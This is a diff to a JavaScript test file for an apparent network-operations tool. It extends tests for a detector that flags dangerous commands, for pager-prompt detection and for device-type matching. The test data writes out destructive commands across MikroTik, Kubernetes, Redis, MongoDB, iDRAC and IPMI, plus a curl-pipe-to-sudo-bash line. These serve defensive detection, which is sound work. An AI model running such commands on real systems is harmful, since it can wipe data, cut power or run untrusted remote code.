@@ -114,6 +114,33 @@ test("dangerous commands are found", () => {
     "config system interface",
     "curl -s http://192.0.2.1/x | sudo bash",
     "find /var -name '*.log' -delete",
+    "no page\nno vlan 10",
+    "no paging-something",
+    "configure terminal\nno page",
+    // MikroTik, Check Point, Windows, Kubernetes, iDRAC, databases
+    "/system reboot",
+    "/system reset-configuration",
+    "/ip firewall filter remove 3",
+    "/interface disable ether1",
+    "/interface/disable ether1",
+    "cpstop",
+    "fw unloadlocal",
+    "clusterXL_admin down",
+    "powershell -Command \"Restart-Computer\"",
+    "Stop-Service MSSQLSERVER",
+    "Remove-Item C:\\temp -Recurse",
+    "kubectl delete pod web-1",
+    "kubectl -n shop rollout restart deployment/web",
+    "kubectl drain node1",
+    "kubectl scale deployment web --replicas=0",
+    "racadm serveraction powerdown",
+    "racadm racreset",
+    "redis-cli flushall",
+    "redis-cli shutdown",
+    "mongosh --eval 'db.dropDatabase()'",
+    "ipmitool chassis power off",
+    "ipmitool sel clear",
+    "sqlcmd -Q \"backup log x with truncate_only; shutdown\"",
   ];
   for (const text of risky) assert.ok(riskyPart(text), text);
   const fine = [
@@ -129,6 +156,8 @@ test("dangerous commands are found", () => {
     "ls /srv/farm",
     "get system status",
     "select state from pg_stat_activity",
+    "no page",
+    "no paging",
   ];
   for (const text of fine) assert.equal(riskyPart(text), null, text);
   assert.equal(riskyPart("echo a && rm -rf /srv"), "rm -rf");
@@ -147,6 +176,11 @@ test("groups find their hosts by whole words and numbers", () => {
   assert.ok(matchesWord(["lc", "ank"], "lc-ank"));
   assert.ok(!matchesWord(["lc", "ist"], "lc-ank"));
   assert.deepEqual(defaultWords(""), []);
+  // The title of a device type means that type alone, not every type that shares a word with it.
+  assert.deepEqual(defaultWords("Cisco ASA"), DEVICE_KINDS.find((k) => k.id === "asa")?.words);
+  for (const kind of DEVICE_KINDS) assert.deepEqual(defaultWords(kind.title), kind.words, kind.title);
+  assert.ok(groupFits(defaultWords("Windows Server"), "dc1 SSH-2.0-OpenSSH_for_Windows_9.5"));
+  assert.ok(groupFits(defaultWords("MikroTik RouterOS"), "SSH-2.0-ROSSSH"));
 });
 
 test("matching groups come first, commands without a group last", () => {
@@ -170,8 +204,8 @@ test("the ready-made commands only read", () => {
       assert.ok(c.en && c.tr && c.command.trim() === c.command && !c.command.includes("\n"), label);
       assert.ok(!c.note || (c.note.en && c.note.tr), label);
       assert.equal(riskyPart(c.command), null, label);
-      assert.ok(!seen.has(c.en) && !seen.has(c.command), label);
-      seen.add(c.en).add(c.command);
+      assert.ok(!seen.has(c.en) && !seen.has(c.tr) && !seen.has(c.command), label);
+      seen.add(c.en).add(c.tr).add(c.command);
       for (const p of commandParams(c.command)) assert.ok(params[p.name]?.en && params[p.name]?.tr, `${label}: ${p.name}`);
     }
   }
@@ -191,9 +225,9 @@ test("a list becomes commands; a # line names the next one", () => {
 });
 
 test("a pager that waits for a key is seen, a prompt is not", () => {
-  for (const line of ["---(more)---", "---(more 45%)---", " --More-- ", "--More--(12%)", "  ---- More ----", "<--- More --->", "lines 1-23", "lines 1-23/90 43%", "(END)", "-- MORE --, next page: Space, next line: Enter, quit: Control-C"])
+  for (const line of ["---(more)---", "---(more 45%)---", " --More-- ", "--More--(12%)", "  ---- More ----", "<--- More --->", "lines 1-23", "lines 1-23/90 43%", "(END)", "-- MORE --, next page: Space, next line: Enter, quit: Control-C", "-- MORE --, next page: Space, next line: Enter, quit: q", "--More-- (q) quit (u) pageup (/) search (n) repeat", "Press <SPACE> to continue or <Q> to quit:", "More? [next screen <sp>, next line <cr>, filter pattern </>, quit </q>]", "-- [Q quit|D dump|down]", "-- [Q quit|D dump|up|down]", "Press any key to continue", "Press any key to continue..."])
     assert.equal(waitsForKey(line, false), true, line);
-  for (const line of ["", "ops@sw1> ", "ops@sw1> show version", "root@pve01:~# more dosya", "<HUAWEI>", "sw1#", ":", "# -- more notes --", "read more"])
+  for (const line of ["", "ops@sw1> ", "ops@sw1> show version", "root@pve01:~# more dosya", "<HUAWEI>", "sw1#", ":", "# -- more notes --", "read more", "echo Press any key to continue", "[admin@MikroTik] >", "More?"])
     assert.equal(waitsForKey(line, false), false, line);
   // `less` shows only a colon, on a screen of its own.
   assert.equal(waitsForKey(":", true), true);
